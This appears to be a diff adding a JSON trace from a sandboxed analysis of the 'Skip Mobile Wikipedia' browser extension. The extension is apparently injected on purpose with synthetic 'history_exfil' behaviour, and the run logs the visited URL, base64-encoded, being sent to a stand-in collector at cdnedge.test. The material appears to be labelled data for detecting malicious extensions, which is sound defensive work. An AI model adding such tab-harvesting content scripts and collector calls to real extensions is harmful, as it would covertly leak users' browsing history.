@@ -1,0 +1,197 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "skip-mobile-wikipedia",
+    "name": "Skip Mobile Wikipedia",
+    "version": "0.2.2"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-28T09:15:43Z",
+    "duration_s": 16.35,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 61439,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "cdnedge.test",
+        "method": "GET",
+        "path": "http://cdnedge.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "author": "Kunal Mehta",
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "description": "A WebExtension that redirects the mobile Wikipedia website to the standard, canonical domain",
+    "homepage_url": "https://git.legoktm.com/legoktm/skip-mobile-wikipedia",
+    "manifest_version": 2,
+    "name": "Skip Mobile Wikipedia",
+    "permissions": [
+      "*://*.wikipedia.org/*",
+      "*://*.wiktionary.org/*",
+      "*://*.wikiquote.org/*",
+      "*://*.wikibooks.org/*",
+      "*://*.wikisource.org/*",
+      "*://*.wikinews.org/*",
+      "*://*.wikiversity.org/*",
+      "*://*.wikimedia.org/*",
+      "*://*.wikidata.org/*",
+      "*://*.wikivoyage.org/*",
+      "*://*.mediawiki.org/*",
+      "cookies",
+      "webRequest",
+      "webRequestBlocking",
+      "tabs",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "version": "0.2.2",
+    "content_scripts": [
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": false,
+      "evasion": false,
+      "collector": "http://cdnedge.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.266,
+      "url": "http://cdnedge.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mx073g77-asiglp",
+      "report_seq": 5,
+      "t_wall": 1795857347741
+    }
+  ],
+  "dom": [],
+  "storage": [],
+  "api": [
+    {
+      "ts": 0.006,
+      "api": "browser.webRequest.onBeforeRequest.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "*://*.wikipedia.org/*",
+            "*://*.wiktionary.org/*",
+            "*://*.wikiquote.org/*",
+            "*://*.wikibooks.org/*",
+            "*://*.wikisource.org/*",
+            "*://*.wikinews.org/*",
+            "*://*.wikiversity.org/*",
+            "*://*.wikimedia.org/*"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "blocking"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mx073g77-asiglp",
+      "report_seq": 2,
+      "t_wall": 1795857345481
+    },
+    {
+      "ts": 0.007,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mx073g77-asiglp",
+      "report_seq": 3,
+      "t_wall": 1795857345482
+    },
+    {
+      "ts": 1.208,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mx073h0h-6g4egc",
+      "report_seq": 2,
+      "t_wall": 1795857347737
+    },
+    {
+      "ts": 2.265,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mx073g77-asiglp",
+      "report_seq": 4,
+      "t_wall": 1795857347740
+    }
+  ]
+}
